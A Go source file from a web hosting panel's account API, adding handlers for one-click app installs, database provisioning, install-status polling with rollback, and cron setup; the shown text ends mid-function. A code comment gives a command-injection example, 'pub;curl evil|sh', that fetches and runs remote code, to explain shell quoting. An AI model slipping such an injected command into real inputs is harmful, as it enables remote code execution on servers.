@@ -1,0 +1,905 @@
+package account
+
+import (
+	"context"
+	"database/sql"
+	"encoding/json"
+	"log/slog"
+	"net/http"
+	"path"
+	"strings"
+	"time"
+
+	"github.com/go-chi/chi/v5"
+	"github.com/google/uuid"
+
+	agentv1 "github.com/pidginhost/phpanel-server-agent/gen/proto/agent/v1"
+
+	"github.com/pidginhost/phpanel/core/internal/appmanifest"
+	"github.com/pidginhost/phpanel/core/internal/httputil"
+	mw "github.com/pidginhost/phpanel/core/internal/middleware"
+	"github.com/pidginhost/phpanel/core/internal/models"
+	"github.com/pidginhost/phpanel/core/internal/repo"
+	"github.com/pidginhost/phpanel/core/internal/service"
+)
+
+// ListInstallableApps returns the enabled app catalog entries in their
+// tenant-safe projection (setup/fetch/env fields omitted).
+// @Summary List installable apps
+// @Tags Account
+// @Security BearerAuth
+// @Success 200 {string} string
+// @Router /account/installable-apps [get]
+func (h *Handler) ListInstallableApps(w http.ResponseWriter, r *http.Request) {
+	rows, err := h.appCatalog.ListEnabled(r.Context())
+	if err != nil {
+		httputil.RespondError(w, http.StatusInternalServerError, "apps_catalog_list_failed")
+		return
+	}
+	views := make([]appmanifest.TenantApp, 0, len(rows))
+	for _, row := range rows {
+		views = append(views, row.Manifest.TenantView())
+	}
+	httputil.RespondJSON(w, http.StatusOK, map[string]any{"apps": views})
+}
+
+// ListInstalledApps returns the apps installed on a domain owned by
+// the authenticated account.
+// @Summary List installed apps for a domain
+// @Tags Account
+// @Security BearerAuth
+// @Param domainID path string true "Domain ID"
+// @Success 200 {string} string
+// @Router /account/domains/{domainID}/apps [get]
+func (h *Handler) ListInstalledApps(w http.ResponseWriter, r *http.Request) {
+	accountID := mw.AccountIDFromCtx(r.Context())
+	domainID, err := uuid.Parse(chi.URLParam(r, "domainID"))
+	if err != nil {
+		httputil.RespondError(w, http.StatusBadRequest, "invalid_domain_id")
+		return
+	}
+	domain, err := h.domains.FindByID(r.Context(), domainID)
+	if err != nil {
+		httputil.RespondError(w, http.StatusInternalServerError, "domain_lookup_failed")
+		return
+	}
+	if domain == nil || domain.AccountID != accountID || domain.Status == models.DomainStatusDeleted {
+		httputil.RespondError(w, http.StatusNotFound, "domain_not_found")
+		return
+	}
+
+	items, err := h.installedApps.ListByDomain(r.Context(), domainID)
+	if err != nil {
+		httputil.RespondError(w, http.StatusInternalServerError, "installed_apps_list_failed")
+		return
+	}
+	if items == nil {
+		items = []models.InstalledApp{}
+	}
+	httputil.RespondJSON(w, http.StatusOK, map[string]any{"apps": items})
+}
+
+// dbChoice selects where a database-backed install stores its data.
+// Source "" / "new" provisions a fresh per-install database (default).
+// Source "existing" installs into an existing tenant-owned database the
+// caller names, isolated by a generated table prefix; it requires a
+// prefix-capable (shared) manifest and a tenant-supplied password.
+type dbChoice struct {
+	Source     string `json:"source"`
+	DatabaseID string `json:"database_id"`
+	Password   string `json:"password"`
+}
+
+// installAppRequest is the body the SPA submits to the generic install endpoint.
+type installAppRequest struct {
+	// Inputs carries the tenant-supplied values matched against the manifest's
+	// InputField schema. Any required field absent here causes a 422.
+	Inputs map[string]string `json:"inputs"`
+	// Path is the optional sub-path under the domain's docroot (e.g. "/blog").
+	// Empty / "/" means install at the domain root.
+	Path string `json:"path"`
+	// SizingLevel selects a preset from the manifest's Sizing table (e.g. "small").
+	// An empty value uses the manifest's Default.
+	SizingLevel string    `json:"sizing_level"`
+	Database    *dbChoice `json:"database,omitempty"`
+}
+
+// installSubdomainAppRequest is the body for subdomain app installs.
+// No path field — subdomain installs always target the subdomain root.
+type installSubdomainAppRequest struct {
+	Inputs      map[string]string `json:"inputs"`
+	SizingLevel string            `json:"sizing_level"`
+	Database    *dbChoice         `json:"database,omitempty"`
+}
+
+// sizingOrEmpty returns the map as-is, or an empty map if it is nil.
+// AgentV1 proto map fields reject nil; passing an empty map is idiomatic.
+func sizingOrEmpty(m map[string]string) map[string]string {
+	if m == nil {
+		return map[string]string{}
+	}
+	return m
+}
+
+// sharedDBName returns the per-tenant shared database name/user derived from the
+// account UUID (tenant_id). Always a valid, ≤32-char SQL identifier, collision-free.
+// IMPORTANT: this derivation must remain byte-identical to the agent's
+// db.SharedDatabaseName, and dbident reserves its shape for tenant-chosen names.
+func sharedDBName(tenantID string) string {
+	hex := strings.ReplaceAll(tenantID, "-", "") // UUID "2b17..-..-.." -> 32 hex chars
+	if len(hex) > 12 {
+		hex = hex[:12]
+	}
+	return "shared_" + hex // e.g. "shared_2b17e0e55411" (19 chars)
+}
+
+// installTarget captures the resolved site coordinates for an app install.
+// SubdomainID is nil for domain-level installs; non-nil for subdomain installs.
+type installTarget struct {
+	DomainID     uuid.UUID
+	SubdomainID  *uuid.UUID
+	SiteDomain   string // hostname sent to the agent (domain.Name or <prefix>.<parent>)
+	DocumentRoot string // absolute docroot passed to the agent
+	SiteURL      string // scheme://SiteDomain[/installPath]
+	InstallPath  string // "" for domain/subdomain root
+}
+
+// runAppInstall executes the shared install orchestration for both domain and
+// subdomain installs. The caller resolves the installTarget (coordinates) and
+// account, then hands off here. Writes the HTTP response.
+func (h *Handler) runAppInstall(
+	w http.ResponseWriter, r *http.Request,
+	accountID uuid.UUID, account *models.Account,
+	t installTarget, slug string, inputs map[string]string, sizingLevel string,
+	choice dbChoice,
+) {
+	// Resolve and validate the manifest.
+	rec, err := h.appCatalog.FindBySlug(r.Context(), slug)
+	if err != nil || rec == nil || !rec.Enabled {
+		httputil.RespondError(w, http.StatusNotFound, "app_not_found")
+		return
+	}
+	m := rec.Manifest
+
+	// Validate tenant-supplied inputs against the manifest schema.
+	if errs := m.ValidateInputs(inputs); errs.HasErrors() {
+		errs.Respond(w)
+		return
+	}
+
+	// Pre-flight: reject an unsupported database engine before any provisioning.
+	if m.Requirements.Database != nil && m.Requirements.Database.Required {
+		engine := m.Requirements.Database.Engine
+		if engine == "" {
+			engine = "mariadb"
+		}
+		switch engine {
+		case "mariadb", "mysql", "postgres", "postgresql":
+			// allowed
+		default:
+			httputil.RespondError(w, http.StatusUnprocessableEntity, "unsupported_database_engine")
+			return
+		}
+	}
+
+	// Dedup: reject if an install already exists at (target, installPath).
+	if t.SubdomainID == nil {
+		existing, _ := h.installedApps.FindByDomainPath(r.Context(), t.DomainID, t.InstallPath)
+		if existing != nil {
+			httputil.RespondError(w, http.StatusConflict, "install_already_exists_at_path")
+			return
+		}
+	} else {
+		existing, _ := h.installedApps.FindBySubdomainPath(r.Context(), *t.SubdomainID, t.InstallPath)
+		if existing != nil {
+			httputil.RespondError(w, http.StatusConflict, "install_already_exists_at_path")
+			return
+		}
+	}
+
+	// Verify the account is placed on a node.
+	if account.NodeID == nil {
+		httputil.RespondError(w, http.StatusConflict, "account_not_placed_on_node")
+		return
+	}
+
+	// Resolve the tenant username for agent requests.
+	user, err := h.users.FindByID(r.Context(), account.UserID)
+	if err != nil {
+		httputil.RespondError(w, http.StatusInternalServerError, "user_lookup_failed")
+		return
+	}
+	username := ""
+	if user != nil {
+		username = user.Username
+	}
+	if username == "" {
+		httputil.RespondError(w, http.StatusInternalServerError, "user_lookup_failed")
+		return
+	}
+
+	// Step 0: ensure the tenant exists on the agent (idempotent; "already exists" tolerated).
+	// We need a domain for the tenant CREATE RPC — use the domain resolved by the caller
+	// (for subdomain installs this is the parent domain).
+	domain, err := h.domains.FindByID(r.Context(), t.DomainID)
+	if err != nil || domain == nil {
+		httputil.RespondError(w, http.StatusInternalServerError, "domain_lookup_failed")
+		return
+	}
+	tenantCreate, err := h.tenants.TenantCreateRequest(r.Context(), accountID, account, username, domain)
+	if err != nil {
+		slog.Error("app install: tenant state load failed", "account_id", accountID, "error", err) // #nosec G706 -- slog JSON handler escapes structured values
+		httputil.RespondError(w, http.StatusInternalServerError, "tenant_state_load_failed")
+		return
+	}
+	tenantCtx, tenantCancel := context.WithTimeout(r.Context(), 30*time.Second)
+	defer tenantCancel()
+	tenantResult, tenantErr := h.applyPusher.PushWithRetry(tenantCtx, *account.NodeID, tenantCreate, service.DefaultRetryPolicy())
+	if tenantErr == nil && tenantResult != nil && !tenantResult.Success {
+		if !strings.Contains(strings.ToLower(tenantResult.Message), "exists") &&
+			!strings.Contains(strings.ToLower(tenantResult.Message), "already") {
+			slog.Error("app install: tenant create rejected", "account_id", accountID, "agent_message", tenantResult.Message) // #nosec G706 -- slog JSON handler escapes structured values
+			httputil.RespondError(w, http.StatusBadGateway, "tenant_provision_rejected: "+tenantResult.Message)
+			return
+		}
+	} else if tenantErr != nil {
+		slog.Error("app install: tenant create failed", "account_id", accountID, "error", tenantErr) // #nosec G706 -- slog JSON handler escapes structured values
+		httputil.RespondError(w, http.StatusBadGateway, "tenant_provision_failed")
+		return
+	}
+
+	// Step 1 (conditional): provision a database when the manifest requires one.
+	var dbMap map[string]string
+	var dbID *uuid.UUID
+	var sharedDatabase bool
+	var sharedRow *models.Database
+	var dbOwned bool // true only for the create-new (default) branch
+
+	if m.Requirements.Database != nil && m.Requirements.Database.Required {
+		// Resolve the engine once; both branches need it.
+		engine := m.Requirements.Database.Engine
+		if engine == "" {
+			engine = "mariadb"
+		}
+
+		// Generate a unique table prefix for this install so multiple installs
+		// can coexist without colliding on table names.
+		// Format: wp_<8 lowercase base32 chars>_ — always starts with a letter,
+		// ends with _, contains only [a-z2-7_].
+		tablePrefix, err := dbIdent("wp_", 8)
+		if err != nil {
+			httputil.RespondError(w, http.StatusInternalServerError, "table_prefix_generation_failed")
+			return
+		}
+		tablePrefix += "_"
+
+		switch strings.ToLower(strings.TrimSpace(choice.Source)) {
+		case "existing":
+			// Install into a database the tenant already owns, isolated by the
+			// generated table prefix. Requires a prefix-capable manifest so a
+			// non-prefixing app cannot collide with other installs in the DB.
+			if !m.Requirements.Database.Shared {
+				httputil.RespondError(w, http.StatusUnprocessableEntity, "app_does_not_support_existing_database")
+				return
+			}
+			dbUUID, perr := uuid.Parse(strings.TrimSpace(choice.DatabaseID))
+			if perr != nil {
+				httputil.RespondError(w, http.StatusBadRequest, "invalid_database_id")
+				return
+			}
+			existingDB, derr := h.databases.FindByID(r.Context(), dbUUID)
+			if derr != nil {
+				httputil.RespondError(w, http.StatusInternalServerError, "db_record_lookup_failed")
+				return
+			}
+			if existingDB == nil || existingDB.AccountID != accountID {
+				httputil.RespondError(w, http.StatusNotFound, "database_not_found")
+				return
+			}
+			if normalizeDBEngine(existingDB.Engine) != normalizeDBEngine(engine) {
+				httputil.RespondError(w, http.StatusUnprocessableEntity, "database_engine_mismatch")
+				return
+			}
+			pass := strings.TrimSpace(choice.Password)
+			if pass == "" {
+				httputil.RespondError(w, http.StatusUnprocessableEntity, "database_password_required")
+				return
+			}
+			dbMap = map[string]string{
+				"name":         existingDB.Name,
+				"user":         existingDB.Username,
+				"password":     pass,
+				"host":         h.tenantDBHost(r.Context(), account, engine),
+				"table_prefix": tablePrefix,
+			}
+			id := existingDB.ID
+			dbID = &id
+			// No plan-check, no Database CREATE, no databases row: nothing to roll back.
+
+		case "managed":
+			sharedName := sharedDBName(accountID.String())
+			sharedRow = &models.Database{
+				AccountID: accountID,
+				Name:      sharedName,
+				Engine:    engine,
+				Username:  sharedName,
+			}
+
+			// Only table_prefix goes in dbMap; agent fills credentials from its own store.
+			dbMap = map[string]string{
+				"table_prefix": tablePrefix,
+			}
+			sharedDatabase = true
+
+		default:
+			// Per-install database branch.
+			dbName, err := dbIdent("app_", 13)
+			if err != nil {
+				httputil.RespondError(w, http.StatusInternalServerError, "db_name_generation_failed")
+				return
+			}
+			dbUser, err := dbIdent("app_", 13)
+			if err != nil {
+				httputil.RespondError(w, http.StatusInternalServerError, "db_user_generation_failed")
+				return
+			}
+			dbPass, err := randomPassword(24)
+			if err != nil {
+				httputil.RespondError(w, http.StatusInternalServerError, "db_pass_generation_failed")
+				return
+			}
+
+			// databases has UNIQUE(domain_id, install_path). Domain installs key by
+			// the URL path; subdomain installs share the parent's domain_id and would
+			// all collide on install_path="" — so key the row by the subdomain's
+			// docroot (unique per subdomain), which also survives subdomain deletes.
+			domainIDptr := t.DomainID
+			dbInstallPath := t.InstallPath
+			if t.SubdomainID != nil {
+				dbInstallPath = t.DocumentRoot
+			}
+			dbRow := &models.Database{
+				AccountID:   accountID,
+				DomainID:    &domainIDptr,
+				InstallPath: dbInstallPath,
+				Name:        dbName,
+				Engine:      engine,
+				Username:    dbUser,
+			}
+			if err := h.limits.AddDatabase(r.Context(), dbRow); err != nil {
+				if respondLimitError(w, err) {
+					return
+				}
+				httputil.RespondError(w, http.StatusInternalServerError, "db_record_create_failed")
+				return
+			}
+			dbOwned = true
+
+			dbCtx, dbCancel := context.WithTimeout(r.Context(), 30*time.Second)
+			defer dbCancel()
+			dbChangeReq := &agentv1.ChangeRequest{
+				TenantId: accountID.String(),
+				Type:     agentv1.ChangeType_CREATE,
+				Change: &agentv1.ChangeRequest_Database{Database: &agentv1.Database{
+					Name:     dbName,
+					Engine:   engine,
+					Username: dbUser,
+					Password: dbPass,
+				}},
+			}
+			dbResult, err := h.applyPusher.PushWithRetry(dbCtx, *account.NodeID, dbChangeReq, service.DefaultRetryPolicy())
+			if err != nil {
+				slog.Error("app install: db push failed", "account_id", accountID, "site_domain", t.SiteDomain, "error", err) // #nosec G706 -- slog JSON handler escapes structured values
+				httputil.RespondError(w, http.StatusBadGateway, "db_provision_failed")
+				return
+			}
+			if dbResult != nil && !dbResult.Success {
+				slog.Error("app install: db push rejected", "account_id", accountID, "agent_message", dbResult.Message) // #nosec G706 -- slog JSON handler escapes structured values
+				httputil.RespondError(w, http.StatusBadGateway, "db_provision_rejected")
+				return
+			}
+
+			dbHost := h.tenantDBHost(r.Context(), account, engine)
+			dbMap = map[string]string{
+				"name":         dbName,
+				"user":         dbUser,
+				"password":     dbPass,
+				"host":         dbHost,
+				"table_prefix": tablePrefix,
+			}
+			id := dbRow.ID
+			dbID = &id
+		}
+	} else {
+		dbMap = map[string]string{}
+		dbID = nil
+	}
+
+	// Step 2: kick off the async install on the agent. The RPC just starts the
+	// background goroutine on the agent and returns a job_id immediately — the
+	// 240s synchronous ceiling is gone. 30s is ample for the gRPC round-trip.
+	// Resolve the agent before taking the account lock. A pool lookup from
+	// inside the transaction could deadlock when waiting creates fill it.
+	client, err := h.applyPusher.ProvisioningClient(r.Context(), *account.NodeID)
+	if err != nil {
+		slog.Error("app install: agent dial failed", "account_id", accountID, "error", err)
+		httputil.RespondError(w, http.StatusBadGateway, "install_failed")
+		return
+	}
+	defer func() {
+		if err := client.Close(); err != nil {
+			slog.Warn("app install: close agent client", "account_id", accountID, "error", err)
+		}
+	}()
+	installReq := &agentv1.InstallAppRequest{
+		TenantId:       accountID.String(),
+		Username:       username,
+		Slug:           m.Slug,
+		Version:        m.Version,
+		DocumentRoot:   t.DocumentRoot,
+		SiteDomain:     t.SiteDomain,
+		SiteUrl:        t.SiteURL,
+		Inputs:         m.CleanInputs(inputs),
+		Db:             dbMap,
+		Sizing:         sizingOrEmpty(m.ResolveSizing(sizingLevel)),
+		SharedDatabase: sharedDatabase,
+	}
+	row := &models.InstalledApp{
+		AccountID:     accountID,
+		DomainID:      t.DomainID,
+		SubdomainID:   t.SubdomainID,
+		AppSlug:       m.Slug,
+		AppVersion:    m.Version,
+		InstallPath:   t.InstallPath,
+		DatabaseID:    dbID,
+		DatabaseOwned: dbOwned,
+		Status:        "installing",
+	}
+	failureStatus, failureCode := http.StatusInternalServerError, "db_record_create_failed"
+	startInstall := func(installs *repo.InstalledAppRepo) error {
+		installCtx, cancelInstall := context.WithTimeout(r.Context(), 30*time.Second)
+		defer cancelInstall()
+		resp, err := client.InstallApp(installCtx, installReq)
+		if err != nil {
+			slog.Error("app install: agent rpc failed", "account_id", accountID, "site_domain", t.SiteDomain, "slug", m.Slug, "error", err) // #nosec G706 -- slog JSON handler escapes structured values
+			failureStatus, failureCode = http.StatusBadGateway, "install_failed"
+			return err
+		}
+		row.AgentJobID = resp.GetJobId()
+		if err := installs.Create(r.Context(), row); err != nil {
+			slog.Error("app install: record create failed", "account_id", accountID, "site_domain", t.SiteDomain, "error", err) // #nosec G706 -- slog JSON handler escapes structured values
+			failureStatus, failureCode = http.StatusInternalServerError, "install_record_failed"
+			return err
+		}
+		return nil
+	}
+	if sharedRow != nil {
+		err = h.limits.WithSharedDatabase(r.Context(), sharedRow, func(tx *sql.Tx) error {
+			row.DatabaseID = &sharedRow.ID
+			return startInstall(repo.NewInstalledAppRepo(tx))
+		})
+	} else {
+		err = startInstall(h.installedApps)
+	}
+	if err != nil {
+		if respondLimitError(w, err) {
+			return
+		}
+		httputil.RespondError(w, failureStatus, failureCode)
+		return
+	}
+
+	targetID := t.DomainID.String()
+	if t.SubdomainID != nil {
+		targetID = t.SubdomainID.String()
+	}
+	h.audit.Log(r, models.AuditCreate, "app_install", targetID, map[string]string{
+		"slug":        m.Slug,
+		"path":        t.InstallPath,
+		"site_domain": t.SiteDomain,
+	})
+
+	// Return 202 Accepted with the installing row so the client has the id
+	// to poll the status endpoint.
+	httputil.RespondJSON(w, http.StatusAccepted, row)
+}
+
+// InstallStatus polls the agent for the current state of an async install and
+// finalizes the panel row (ready+url+cron, or failed+db-rollback) on first
+// terminal state. Subsequent calls on a terminal row are idempotent — the
+// stored state is returned directly without re-contacting the agent.
+//
+// @Summary Get async install status
+// @Tags Account
+// @Security BearerAuth
+// @Param domainID path string true "Domain ID"
+// @Param installID path string true "Install ID"
+// @Success 200 {string} string
+// @Router /account/domains/{domainID}/apps/installs/{installID} [get]
+func (h *Handler) InstallStatus(w http.ResponseWriter, r *http.Request) {
+	accountID := mw.AccountIDFromCtx(r.Context())
+	installID, err := uuid.Parse(chi.URLParam(r, "installID"))
+	if err != nil {
+		httputil.RespondError(w, http.StatusBadRequest, "invalid_install_id")
+		return
+	}
+
+	row, err := h.installedApps.FindByID(r.Context(), installID)
+	if err != nil {
+		httputil.RespondError(w, http.StatusInternalServerError, "install_lookup_failed")
+		return
+	}
+	if row == nil || row.AccountID != accountID {
+		httputil.RespondError(w, http.StatusNotFound, "install_not_found")
+		return
+	}
+
+	// Terminal rows are returned directly — idempotent, no agent call.
+	if row.Status != "installing" {
+		httputil.RespondJSON(w, http.StatusOK, row)
+		return
+	}
+
+	// Still installing — check with the agent.
+	account, err := h.accounts.FindByID(r.Context(), accountID)
+	if err != nil || account == nil {
+		httputil.RespondError(w, http.StatusInternalServerError, "account_lookup_failed")
+		return
+	}
+	if account.NodeID == nil {
+		// No node — cannot poll; mark failed immediately.
+		row.Status = "failed"
+		if row.DatabaseOwned && row.DatabaseID != nil {
+			// Account had a node when the install fired (install requires a node), so the
+			// physical DB was provisioned. Without a node now we cannot push the DELETE;
+			// log a warning so an operator can clean it up manually.
+			slog.Warn("install status: no-node rollback — cannot drop physical DB, node removed after install; delete panel row only",
+				"install_id", installID, "db_id", *row.DatabaseID) // #nosec G706 -- slog JSON handler escapes structured values
+			if delErr := h.databases.Delete(r.Context(), *row.DatabaseID); delErr != nil {
+				slog.Warn("install status: no-node rollback db row failed", "install_id", installID, "db_id", *row.DatabaseID, "error", delErr) // #nosec G706 -- slog JSON handler escapes structured values
+			}
+		}
+		_ = h.installedApps.Update(r.Context(), row)
+		row, _ = h.installedApps.FindByID(r.Context(), installID)
+		httputil.RespondJSON(w, http.StatusOK, row)
+		return
+	}
+
+	st, err := h.applyPusher.InstallAppStatus(r.Context(), *account.NodeID, &agentv1.InstallAppStatusRequest{
+		JobId: row.AgentJobID,
+	})
+	if err != nil {
+		// Transient RPC error — do NOT mark failed. Let the client re-poll.
+		slog.Warn("install status: agent rpc error (transient)", "install_id", installID, "error", err) // #nosec G706 -- slog JSON handler escapes structured values
+		httputil.RespondError(w, http.StatusBadGateway, "agent_rpc_error")
+		return
+	}
+
+	switch {
+	case st.GetState() == agentv1.InstallJobState_RUNNING:
+		// Still running — return the current (installing) row unchanged.
+		httputil.RespondJSON(w, http.StatusOK, row)
+		return
+
+	case st.GetState() == agentv1.InstallJobState_SUCCEEDED && st.GetFound():
+		// Finalize: attempt a conditional transition installing→ready.
+		// MarkReady returns false if another concurrent poll already finalized the row,
+		// making cron provisioning exactly-once under concurrent status polls (M2).
+		ok, err := h.installedApps.MarkReady(r.Context(), installID, st.GetUrl())
+		if err != nil {
+			slog.Error("install status: MarkReady failed", "install_id", installID, "error", err) // #nosec G706 -- slog JSON handler escapes structured values
+			httputil.RespondError(w, http.StatusInternalServerError, "install_update_failed")
+			return
+		}
+
+		if ok {
+			// This poll won the race — provision manifest cron jobs exactly once.
+			// Re-resolve the manifest so we do not depend on in-memory state from
+			// the install request (this path runs on a different request entirely).
+			if rec, cerr := h.appCatalog.FindBySlug(r.Context(), row.AppSlug); cerr == nil && rec != nil {
+				// Derive docroot and siteURL from the stored domain + install_path.
+				// For subdomain installs row.InstallPath is always ""; docroot comes from the subdomain.
+				domain, derr := h.domains.FindByID(r.Context(), row.DomainID)
+				if derr == nil && domain != nil {
+					var docroot, siteURL string
+					if row.SubdomainID != nil {
+						// Subdomain install: look up the subdomain for its DocumentRoot.
+						sub, serr := h.subdomains.FindByID(r.Context(), *row.SubdomainID)
+						if serr == nil && sub != nil {
+							docroot = sub.DocumentRoot
+							// Cron's working directory is not the tenant home.
+							if docroot != "" && !path.IsAbs(docroot) {
+								docroot = path.Join(account.HomeDir, docroot)
+							}
+							scheme := "http"
+							if domain.SSLEnabled {
+								scheme = "https"
+							}
+							siteURL = scheme + "://" + sub.Prefix + "." + domain.Name
+						}
+					} else {
+						// Domain-level install.
+						docroot = wordpressDocumentRoot(domain, row.InstallPath)
+						scheme := "http"
+						if domain.SSLEnabled {
+							scheme = "https"
+						}
+						siteURL = scheme + "://" + domain.Name + row.InstallPath
+					}
+					if docroot != "" {
+						for i := range rec.Manifest.Cron {
+							c := rec.Manifest.Cron[i]
+							cmd := renderCronCommand(c.Command, docroot, siteURL)
+							if validateCronSchedule(c.Schedule) != "" || strings.TrimSpace(cmd) == "" ||
+								len(cmd) > maxCronCommandLen || containsCronLineBreak(cmd) || containsCronLineBreak(c.Comment) {
+								slog.Warn("install status: skipping invalid manifest cron entry", "install_id", installID, "slug", row.AppSlug, "index", i) // #nosec G706 -- slog JSON handler escapes structured values
+								continue
+							}
+							job := &models.CronJob{
+								AccountID:      accountID,
+								Schedule:       strings.TrimSpace(c.Schedule),
+								Command:        strings.TrimSpace(cmd),
+								Comment:        strings.TrimSpace(c.Comment),
+								Enabled:        true,
+								InstalledAppID: &row.ID,
+							}
+							if err := h.cronJobs.Create(r.Context(), job); err != nil {
+								slog.Warn("install status: cron job create failed", "install_id", installID, "slug", row.AppSlug, "error", err) // #nosec G706 -- slog JSON handler escapes structured values
+								continue
+							}
+							h.events.Emit(r.Context(), service.Event{Type: service.EventCronJobCreated, AccountID: accountID, CronJob: job})
+						}
+					}
+				}
+			}
+		}
+
+		// Re-fetch for DB-stamped updated_at regardless of who won the race.
+		if fresh, ferr := h.installedApps.FindByID(r.Context(), installID); ferr == nil && fresh != nil {
+			row = fresh
+		}
+		httputil.RespondJSON(w, http.StatusOK, row)
+		return
+
+	default:
+		// FAILED, not found on the agent (found=false lands here via SUCCEEDED guard — M1
+		// defensive fix), or any other non-running terminal state — finalize as failed.
+		row.Status = "failed"
+		// Roll back the database ONLY if this install created it (create-new branch,
+		// DatabaseOwned=true). Use-existing and shared-db rows are pre-existing tenant
+		// data — never delete them on rollback.
+		if row.DatabaseOwned && row.DatabaseID != nil {
+			dbRow, lerr := h.databases.FindByID(r.Context(), *row.DatabaseID)
+			if lerr == nil && dbRow != nil {
+				// Push a Database DELETE to the agent to drop the physical database that
+				// was provisioned during install. Best-effort: log on error, do not fail
+				// the status response.
+				dbDelCtx, dbDelCancel := context.WithTimeout(r.Context(), 30*time.Second)
+				dbDelReq := &agentv1.ChangeRequest{
+					TenantId: accountID.String(),
+					Type:     agentv1.ChangeType_DELETE,
+					Change: &agentv1.ChangeRequest_Database{Database: &agentv1.Database{
+						Name:     dbRow.Name,
+						Engine:   dbRow.Engine,
+						Username: dbRow.Username,
+					}},
+				}
+				if _, pushErr := h.applyPusher.PushWithRetry(dbDelCtx, *account.NodeID, dbDelReq, service.DefaultRetryPolicy()); pushErr != nil {
+					slog.Warn("install status: rollback db push failed (physical DB may be orphaned)",
+						"install_id", installID, "db_id", *row.DatabaseID, "db_name", dbRow.Name, "error", pushErr) // #nosec G706 -- slog JSON handler escapes structured values
+				}
+				dbDelCancel()
+				if delErr := h.databases.Delete(r.Context(), *row.DatabaseID); delErr != nil {
+					slog.Warn("install status: rollback db row failed", "install_id", installID, "db_id", *row.DatabaseID, "error", delErr) // #nosec G706 -- slog JSON handler escapes structured values
+				}
+			}
+		}
+		if err := h.installedApps.Update(r.Context(), row); err != nil {
+			slog.Error("install status: update to failed failed", "install_id", installID, "error", err) // #nosec G706 -- slog JSON handler escapes structured values
+		}
+		// Re-fetch for fresh updated_at.
+		if fresh, ferr := h.installedApps.FindByID(r.Context(), installID); ferr == nil && fresh != nil {
+			row = fresh
+		}
+		httputil.RespondJSON(w, http.StatusOK, row)
+	}
+}
+
+// shellSingleQuote wraps s in single quotes (escaping embedded single quotes as
+// '\”) so the value is one inert shell token — no metacharacter interpretation.
+// Example: `pub;curl evil|sh` → `'pub;curl evil|sh'`
+// Example: `a'b`              → `'a'\”b'`
+func shellSingleQuote(s string) string {
+	return "'" + strings.ReplaceAll(s, "'", `'\''`) + "'"
+}
+
+// renderCronCommand substitutes the operator-curated cron command's {{ docroot }}
+// and {{ site.url }} placeholders. Tenant-controlled values are shell-single-quoted
+// before substitution so that shell metacharacters in the docroot or URL cannot
+// execute additional commands when the crontab line is evaluated by /bin/sh.
+func renderCronCommand(cmd, docroot, siteURL string) string {
+	dq := shellSingleQuote(docroot)
+	sq := shellSingleQuote(siteURL)
+	cmd = strings.ReplaceAll(cmd, "{{ docroot }}", dq)
+	cmd = strings.ReplaceAll(cmd, "{{docroot}}", dq)
+	cmd = strings.ReplaceAll(cmd, "{{ site.url }}", sq)
+	cmd = strings.ReplaceAll(cmd, "{{site.url}}", sq)
+	return cmd
+}
+
+// InstallApp is the generic one-click app installer. It orchestrates:
+//  1. Domain + slug validation.
+//  2. Input validation against the manifest schema.
+//  3. Tenant CREATE on the agent (idempotent; "already exists" is tolerated).
+//  4. Database provisioning on the agent (when the manifest requires one).
+//  5. Agent InstallApp RPC.
+//  6. Panel-side installed_apps row creation.
+//  7. Manifest cron entries provisioned as panel cron jobs (best-effort).
+//
+// @Summary Install an app on a domain
+// @Tags Account
+// @Security BearerAuth
+// @Accept json
+// @Produce json
+// @Param domainID path string true "Domain ID"
+// @Param slug path string true "App slug"
+// @Param body body installAppRequest true "Install request"
+// @Success 200 {string} string
+// @Router /account/domains/{domainID}/apps/{slug}/install [post]
+func (h *Handler) InstallApp(w http.ResponseWriter, r *http.Request) {
+	if h.applyPusher == nil {
+		httputil.RespondError(w, http.StatusServiceUnavailable, "agent_dialer_not_configured")
+		return
+	}
+
+	accountID := mw.AccountIDFromCtx(r.Context())
+	domainID, err := uuid.Parse(chi.URLParam(r, "domainID"))
+	if err != nil {
+		httputil.RespondError(w, http.StatusBadRequest, "invalid_domain_id")
+		return
+	}
+	slug := chi.URLParam(r, "slug")
+
+	// Verify the domain exists and belongs to this account.
+	domain, err := h.domains.FindByID(r.Context(), domainID)
+	if err != nil || domain == nil || domain.AccountID != accountID || domain.Status == models.DomainStatusDeleted {
+		httputil.RespondError(w, http.StatusNotFound, "domain_not_found")
+		return
+	}
+
+	// Decode request body.
+	var req installAppRequest
+	if err := json.NewDecoder(r.Body).Decode(&req); err != nil {
+		httputil.RespondError(w, http.StatusBadRequest, "invalid_request_body")
+		return
+	}
+
+	// Normalise and validate the install path.
+	installPath, err := normalizeInstallPath(req.Path)
+	if err != nil {
+		httputil.RespondError(w, http.StatusBadRequest, "invalid_path")
+		return
+	}
+
+	// Domain-only dedup check against the databases table (WordPress installs
+	// record their path here). A generic install onto that path would corrupt
+	// the existing site. Subdomain installs have distinct docroots so they
+	// skip this check.
+	existingDBs, _ := h.databases.ListByDomain(r.Context(), domainID)
+	for _, d := range existingDBs {
+		if d.InstallPath == installPath {
+			httputil.RespondError(w, http.StatusConflict, "install_already_exists_at_path")
+			return
+		}
+	}
+
+	// Resolve the account and verify it is placed on a node.
+	account, err := h.accounts.FindByID(r.Context(), accountID)
+	if err != nil || account == nil {
+		httputil.RespondError(w, http.StatusNotFound, "account_not_found")
+		return
+	}
+
+	// Compute docroot and site URL using the same logic as InstallWordPress.
+	scheme := "http"
+	if domain.SSLEnabled && h.probeAccountHTTPS(r.Context(), account, domain.Name) {
+		scheme = "https"
+	}
+	docRoot := wordpressDocumentRoot(domain, installPath)
+	siteURL := scheme + "://" + domain.Name + installPath
+
+	t := installTarget{
+		DomainID:     domainID,
+		SubdomainID:  nil,
+		SiteDomain:   domain.Name,
+		DocumentRoot: docRoot,
+		SiteURL:      siteURL,
+		InstallPath:  installPath,
+	}
+
+	var choice dbChoice
+	if req.Database != nil {
+		choice = *req.Database
+	}
+	h.runAppInstall(w, r, accountID, account, t, slug, req.Inputs, req.SizingLevel, choice)
+}
+
+// InstallAppOnSubdomain is the generic one-click installer scoped to a subdomain.
+// The app is installed at the subdomain's document root, served at <prefix>.<parent>.
+//
+// @Summary Install an app on a subdomain
+// @Tags Account
+// @Security BearerAuth
+// @Accept json
+// @Produce json
+// @Param subdomainID path string true "Subdomain ID"
+// @Param slug path string true "App slug"
+// @Param body body installSubdomainAppRequest true "Install request"
+// @Success 200 {string} string
+// @Router /account/subdomains/{subdomainID}/apps/{slug}/install [post]
+func (h *Handler) InstallAppOnSubdomain(w http.ResponseWriter, r *http.Request) {
+	if h.applyPusher == nil {
